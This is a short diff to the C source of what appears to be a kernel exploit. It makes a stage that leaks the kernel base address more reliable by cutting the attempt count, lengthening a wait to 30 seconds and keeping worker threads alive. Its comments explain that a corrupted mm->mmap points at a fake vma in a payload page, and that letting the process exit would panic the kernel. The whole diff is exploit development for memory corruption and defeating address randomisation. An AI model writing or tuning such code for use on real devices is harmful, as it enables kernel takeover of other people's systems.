@@ -1,6 +1,6 @@
 #include "common.h"
 
-#define SLIDE_MAX_ATTEMPTS 20
+#define SLIDE_MAX_ATTEMPTS 3
 #define SLIDE_CONSUME_DELAY 2000
 #define SLIDE_PSELECT_NFDS PSELECT_ROUTE_NFDS
 #define SLIDE_WAIT_SECONDS 2
@@ -432,7 +432,12 @@ uint64_t slide_child_leak_stext(void) {
   int qerrno = errno;
   pr_info("slide requeue ret=%ld errno=%d\n", qret, qerrno);
 
-  for (int i = 0; i < 100 && !atomic_load(&slide_route_done); i++) {
+  /* 30s, not 10s: on this device the sched_setattr chain walk has been
+   * observed to take ~10-13s under load (consumer's "sched" print shows up
+   * only during the next attempt otherwise).  A shorter timeout makes the
+   * parent abandon a route that is still about to complete, which starts a
+   * cascade of poisoned slide children. */
+  for (int i = 0; i < 300 && !atomic_load(&slide_route_done); i++) {
     usleep(100000);
   }
   if (!atomic_load(&slide_route_done)) {
@@ -481,10 +486,11 @@ int slide_leak_kernel_base(void) {
        * group (and the waiter's stack) alive instead. */
       int sched_calls = atomic_load(&slide_consume_calls);
       int sched_ret = atomic_load(&slide_consume_last_sched_ret);
-      if (!stext && (sched_calls == 0 || sched_ret != -1)) {
-        _exit(1);
-      }
       if (!stext) {
+        /* NEVER exit with this mm: the slide write makes mm->mmap point at
+         * the fake vma in the payload page; exit_mmap() would then walk it
+         * (bad pgd -> panic, seen as pid 15001 "true" in unmap_page_range).
+         * Keep the whole thread group (and the waiter stacks) alive. */
         pr_warning("slide worker keeps route threads alive stext=%016llx "
                    "calls=%d last_sched_ret=%d\n",
                    (unsigned long long)stext, sched_calls, sched_ret);
